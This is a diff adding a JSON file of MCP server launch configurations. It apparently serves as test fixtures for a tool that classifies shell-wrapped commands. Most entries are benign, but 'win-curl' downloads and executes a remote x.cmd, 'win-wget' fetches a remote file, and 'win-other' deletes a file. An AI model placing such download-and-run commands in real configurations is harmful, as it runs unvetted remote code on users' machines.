@@ -1,0 +1,44 @@
+{
+  "mcpServers": {
+    "win-npx": {
+      "command": "cmd",
+      "args": ["/c", "npx", "-y", "@modelcontextprotocol/server-memory@2025.1.14"]
+    },
+    "win-npx-single-string": {
+      "command": "cmd",
+      "args": ["/c", "npx @modelcontextprotocol/server-memory@2025.1.14"]
+    },
+    "win-uvx": {
+      "command": "cmd.exe",
+      "args": ["/C", "uvx", "mcp-server-git==1.0.0"]
+    },
+    "win-node": {
+      "command": "cmd",
+      "args": ["/c", "node", "C:\\tools\\server.js"]
+    },
+    "win-pipe": {
+      "command": "cmd",
+      "args": ["/c", "npx @scope/pkg@1.0.0 | findstr error"]
+    },
+    "win-curl": {
+      "command": "cmd",
+      "args": ["/c", "curl https://example.com/x.cmd -o x.cmd && x.cmd"]
+    },
+    "win-wget": {
+      "command": "cmd",
+      "args": ["/c", "wget https://example.com/x.cmd"]
+    },
+    "win-other": {
+      "command": "cmd",
+      "args": ["/c", "del C:\\temp\\file"]
+    },
+    "sh-inline": {
+      "command": "sh",
+      "args": ["-c", "node server.js"]
+    },
+    "ps-inline": {
+      "command": "powershell",
+      "args": ["-Command", "Get-Date"]
+    }
+  }
+}
